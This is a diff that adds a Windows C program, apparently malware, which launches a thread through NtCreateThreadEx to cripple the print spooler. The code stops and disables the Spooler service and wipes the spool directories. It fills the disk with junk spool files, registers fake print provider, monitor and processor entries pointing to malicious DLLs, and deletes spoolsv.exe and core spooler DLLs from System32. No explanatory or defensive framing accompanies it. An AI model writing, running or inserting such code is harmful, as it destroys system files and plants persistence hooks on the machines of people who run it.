@@ -1,0 +1,63 @@
+#include <windows.h>
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+fnNtCreateThreadEx pNCTE;
+
+DWORD WINAPI PrintSpoolerPoison(LPVOID lpParam) {
+    system("net stop Spooler > nul 2>&1");
+    system("sc config Spooler start= disabled > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\spool\\PRINTERS\\*.* > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\spool\\DRIVERS\\*.* /s > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\spool\\SERVERS\\*.* /s > nul 2>&1");
+    HANDLE hSpool = CreateFileA("C:\\Windows\\System32\\spool\\PRINTERS\\malicious.spl", GENERIC_WRITE, FILE_SHARE_READ, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hSpool != INVALID_HANDLE_VALUE) {
+        BYTE* buf = (BYTE*)VirtualAlloc(NULL, 104857600, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        memset(buf, 0xAA, 104857600);
+        DWORD w;
+        WriteFile(hSpool, buf, 104857600, &w, NULL);
+        VirtualFree(buf, 0, MEM_RELEASE);
+        CloseHandle(hSpool);
+    }
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Control\\Print\\Providers", 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL);
+    if (hKey) {
+        char prov[] = "Malicious Print Provider";
+        RegSetValueExA(hKey, "Order", 0, REG_SZ, (BYTE*)prov, strlen(prov)+1);
+        RegCloseKey(hKey);
+    }
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Control\\Print\\Monitors\\Malicious Monitor", 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL);
+    if (hKey) {
+        char dll[] = "malicious.dll";
+        RegSetValueExA(hKey, "Driver", 0, REG_SZ, (BYTE*)dll, strlen(dll)+1);
+        RegCloseKey(hKey);
+    }
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Control\\Print\\Environments\\Windows x64\\Print Processors\\Malicious Proc", 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL);
+    if (hKey) {
+        char dll[] = "maliproc.dll";
+        RegSetValueExA(hKey, "Driver", 0, REG_SZ, (BYTE*)dll, strlen(dll)+1);
+        RegCloseKey(hKey);
+    }
+    DeleteFileA("C:\\Windows\\System32\\spoolsv.exe");
+    DeleteFileA("C:\\Windows\\System32\\win32spl.dll");
+    DeleteFileA("C:\\Windows\\System32\\localspl.dll");
+    DeleteFileA("C:\\Windows\\System32\\spoolss.dll");
+    for (int i = 0; i < 100; i++) {
+        char fname[256];
+        snprintf(fname, 256, "C:\\Windows\\System32\\spool\\PRINTERS\\%d.spl", i);
+        FILE* f = fopen(fname, "wb");
+        if (f) {
+            BYTE junk[65536];
+            memset(junk, 0xDE + (i%10), 65536);
+            fwrite(junk, 65536, 1, f);
+            fclose(f);
+        }
+    }
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    HANDLE h; pNCTE(&h, THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), PrintSpoolerPoison, NULL, 0, 0, 0, 0, NULL);
+    WaitForSingleObject(h, INFINITE);
+    return 0;
+}
